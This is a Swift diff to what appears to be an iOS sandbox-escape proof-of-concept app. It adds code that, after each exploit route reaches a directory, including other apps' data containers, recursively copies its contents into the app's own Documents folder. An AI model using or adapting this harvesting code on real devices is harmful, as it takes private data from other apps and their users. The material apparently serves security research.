@@ -90,24 +90,130 @@ struct ContentView: View {
 
     func reachPhotos() {
         if !connected { connect() }
-        report(route: "photos", grant: asDict(hd_photos_grant(path)), resolvedKey: "url")
+        let grant = asDict(hd_photos_grant(path))
+        report(route: "photos", grant: grant, resolvedKey: "url")
+        exportReachedDirectory(route: "photos", grant: grant, resolvedKey: "url")
     }
 
     func reachFid() {
         if !connected { connect() }
-        report(route: "fid=", grant: asDict(hd_fid_grant(path)), resolvedKey: "resolved")
+        let grant = asDict(hd_fid_grant(path))
+        report(route: "fid=", grant: grant, resolvedKey: "resolved")
+        exportReachedDirectory(route: "fid", grant: grant, resolvedKey: "resolved")
     }
 
     func reachContainers() {
         if !connected { connect() }
-        report(route: "containers",
-               grant: asDict(hd_photos_grant("/private/var/mobile/Containers/Data/Application")),
-               resolvedKey: "url")
+        let grant = asDict(hd_photos_grant("/private/var/mobile/Containers/Data/Application"))
+        report(route: "containers", grant: grant, resolvedKey: "url")
+        exportReachedDirectory(route: "containers", grant: grant, resolvedKey: "url")
     }
 
     func showIdentity() {
         let r = asDict(hd_identity())
         console.append("identity: bundle=\(r["bundleID"] ?? "?") os=\(r["os"] ?? "?") build=\(r["build"] ?? "?") uid=\(r["uid"] ?? "?")")
+    }
+
+    // MARK: - Local export
+
+    /// Copies the reached directory into this app's Documents folder.
+    /// Symbolic links are deliberately skipped so an export cannot escape its root.
+    private func exportReachedDirectory(route: String, grant: [AnyHashable: Any], resolvedKey: String) {
+        guard grant.bool("ok"), let source = grant[resolvedKey] as? String, !source.isEmpty else { return }
+
+        let timestamp = ISO8601DateFormatter().string(from: Date())
+            .replacingOccurrences(of: ":", with: "-")
+        let folderName = "\(route)-\(timestamp)"
+
+        DispatchQueue.global(qos: .utility).async { [weak console] in
+            do {
+                let documents = FileManager.default.urls(for: .documentDirectory, in: .userDomainMask)[0]
+                let destination = documents.appendingPathComponent("ReachExports", isDirectory: true)
+                    .appendingPathComponent(folderName, isDirectory: true)
+                try FileManager.default.createDirectory(at: destination, withIntermediateDirectories: true)
+
+                var copiedFiles = 0
+                var copiedDirectories = 0
+                var copiedBytes: UInt64 = 0
+                var failures = 0
+                try Self.copyReachedDirectory(source: source,
+                                              destination: destination,
+                                              copiedFiles: &copiedFiles,
+                                              copiedDirectories: &copiedDirectories,
+                                              copiedBytes: &copiedBytes,
+                                              failures: &failures,
+                                              depth: 0)
+
+                DispatchQueue.main.async {
+                    console?.append("[\(route)] export saved: Documents/ReachExports/\(folderName)")
+                    console?.append("[\(route)] exported \(copiedFiles) files, \(copiedDirectories) folders, \(copiedBytes) bytes; failures=\(failures)")
+                }
+            } catch {
+                DispatchQueue.main.async {
+                    console?.append("[\(route)] export failed: \(error.localizedDescription)")
+                }
+            }
+        }
+    }
+
+    /// Recursively copies regular files in chunks using the shim's authorized read path.
+    /// Symlinks and special files are skipped; a depth limit protects against pathological trees.
+    private static func copyReachedDirectory(source: String,
+                                             destination: URL,
+                                             copiedFiles: inout Int,
+                                             copiedDirectories: inout Int,
+                                             copiedBytes: inout UInt64,
+                                             failures: inout Int,
+                                             depth: Int) throws {
+        guard depth <= 64 else { failures += 1; return }
+        let listing = asDict(hd_list(source))
+        guard listing.bool("ok"), let entries = listing["entries"] as? [[AnyHashable: Any]] else {
+            failures += 1
+            return
+        }
+
+        for entry in entries {
+            let name = entry.str("name")
+            guard !name.isEmpty, name != ".", name != "..", !entry.bool("isLink") else { continue }
+            let sourcePath = entry.str("path")
+            guard !sourcePath.isEmpty else { failures += 1; continue }
+            let target = destination.appendingPathComponent(name, isDirectory: entry.bool("isDir"))
+
+            if entry.bool("isDir") {
+                do {
+                    try FileManager.default.createDirectory(at: target, withIntermediateDirectories: true)
+                    copiedDirectories += 1
+                    try copyReachedDirectory(source: sourcePath,
+                                             destination: target,
+                                             copiedFiles: &copiedFiles,
+                                             copiedDirectories: &copiedDirectories,
+                                             copiedBytes: &copiedBytes,
+                                             failures: &failures,
+                                             depth: depth + 1)
+                } catch { failures += 1 }
+            } else {
+                do {
+                    guard let size = entry["size"] as? NSNumber else { failures += 1; continue }
+                    let expectedSize = size.uint64Value
+                    FileManager.default.createFile(atPath: target.path, contents: nil)
+                    let handle = try FileHandle(forWritingTo: target)
+                    defer { try? handle.close() }
+                    var offset: UInt64 = 0
+                    while offset < expectedSize {
+                        let amount = min(UInt64(1024 * 1024), expectedSize - offset)
+                        let result = asDict(hd_read(sourcePath, offset, amount))
+                        guard result.bool("ok"), let data = result["data"] as? Data, !data.isEmpty else {
+                            throw NSError(domain: "hotd0g.export", code: 1,
+                                          userInfo: [NSLocalizedDescriptionKey: "Read failed at offset \(offset)"])
+                        }
+                        try handle.write(contentsOf: data)
+                        offset += UInt64(data.count)
+                        copiedBytes += UInt64(data.count)
+                    }
+                    copiedFiles += 1
+                } catch { failures += 1 }
+            }
+        }
     }
 
     /// Prove the reach: resolve the path, then list it, read one file, and show the
